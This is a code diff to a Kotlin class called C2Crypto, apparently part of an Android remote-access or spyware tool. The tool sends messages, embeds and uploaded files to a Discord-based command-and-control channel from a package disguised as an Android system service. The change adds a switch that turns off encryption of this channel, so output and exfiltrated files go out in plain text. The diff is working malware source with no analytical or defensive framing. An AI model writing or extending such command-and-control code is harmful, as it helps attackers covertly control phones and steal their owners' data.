@@ -6,57 +6,69 @@ import com.android.security.services.system.EmbedField
 
 class C2Crypto(private val inner: C2Output) : C2Output {
 
-    private fun enc(s: String) = OpsCrypto.encrypt(s)
-    private fun dec(s: String) = OpsCrypto.decrypt(s)
+    private fun enc(s: String) = if (enabled) OpsCrypto.encrypt(s) else s
+    private fun dec(s: String) = if (enabled) OpsCrypto.decrypt(s) else s
 
     override fun sendMsg(text: String) {
-        inner.sendMsg("🔒 ${enc(text)}")
+        inner.sendMsg(if (enabled) "🔒 ${enc(text)}" else text)
     }
 
     override fun sendMsgAwait(text: String): String? {
-        return inner.sendMsgAwait("🔒 ${enc(text)}")
+        return inner.sendMsgAwait(if (enabled) "🔒 ${enc(text)}" else text)
     }
 
     override fun sendEmbed(content: String, embed: DiscordEmbed) {
-        val safe = DiscordEmbed(
-            title = "🔒 Secure Message",
-            description = enc(embed.description),
-            color = embed.color,
-            fields = embed.fields.map { f ->
-                EmbedField(enc(f.name), enc(f.value), f.inline)
-            },
-            footer = if (embed.footer.isNotBlank()) enc(embed.footer) else "",
-            timestamp = embed.timestamp
-        )
-        inner.sendEmbed(enc(content), safe)
+        if (enabled) {
+            val safe = DiscordEmbed(
+                title = "🔒 Secure Message",
+                description = enc(embed.description),
+                color = embed.color,
+                fields = embed.fields.map { f ->
+                    EmbedField(enc(f.name), enc(f.value), f.inline)
+                },
+                footer = if (embed.footer.isNotBlank()) enc(embed.footer) else "",
+                timestamp = embed.timestamp
+            )
+            inner.sendEmbed("🔒 ${enc(content)}", safe)
+        } else {
+            inner.sendEmbed(content, embed)
+        }
     }
 
     override fun sendFile(text: String, fileName: String, fileBytes: ByteArray) {
-        val encName = "${fileName}.enc"
-        val encBytes = OpsCrypto.encryptBytes(fileBytes)
-        inner.sendFile("🔒 ${enc(text)}", encName, encBytes)
+        if (enabled) {
+            val encName = "${fileName}.enc"
+            val encBytes = OpsCrypto.encryptBytes(fileBytes)
+            inner.sendFile("🔒 ${enc(text)}", encName, encBytes)
+        } else {
+            inner.sendFile(text, fileName, fileBytes)
+        }
     }
 
     override fun sendLargeOutput(prefix: String, content: String) {
-        inner.sendMsg("🔒 ${enc("$prefix\n$content")}")
+        inner.sendMsg(if (enabled) "🔒 ${enc("$prefix\n$content")}" else "$prefix\n$content")
     }
 
     override fun editMsg(messageId: String, newText: String) {
-        inner.editMsg(messageId, "🔒 ${enc(newText)}")
+        inner.editMsg(messageId, if (enabled) "🔒 ${enc(newText)}" else newText)
     }
 
     override fun editEmbed(messageId: String, content: String, embed: DiscordEmbed) {
-        val safe = DiscordEmbed(
-            title = "🔒 Secure Message",
-            description = enc(embed.description),
-            color = embed.color,
-            fields = embed.fields.map { f ->
-                EmbedField(enc(f.name), enc(f.value), f.inline)
-            },
-            footer = if (embed.footer.isNotBlank()) enc(embed.footer) else "",
-            timestamp = embed.timestamp
-        )
-        inner.editEmbed(messageId, enc(content), safe)
+        if (enabled) {
+            val safe = DiscordEmbed(
+                title = "🔒 Secure Message",
+                description = enc(embed.description),
+                color = embed.color,
+                fields = embed.fields.map { f ->
+                    EmbedField(enc(f.name), enc(f.value), f.inline)
+                },
+                footer = if (embed.footer.isNotBlank()) enc(embed.footer) else "",
+                timestamp = embed.timestamp
+            )
+            inner.editEmbed(messageId, enc(content), safe)
+        } else {
+            inner.editEmbed(messageId, content, embed)
+        }
     }
 
     override fun deleteMsg(messageId: String) = inner.deleteMsg(messageId)
@@ -76,6 +88,8 @@ class C2Crypto(private val inner: C2Output) : C2Output {
     override fun getChannelId(): String? = inner.getChannelId()
 
     companion object {
+        @Volatile var enabled = false
+
         fun decryptPayload(payload: String?): String? {
             if (payload == null) return null
             val trimmed = payload.trim()
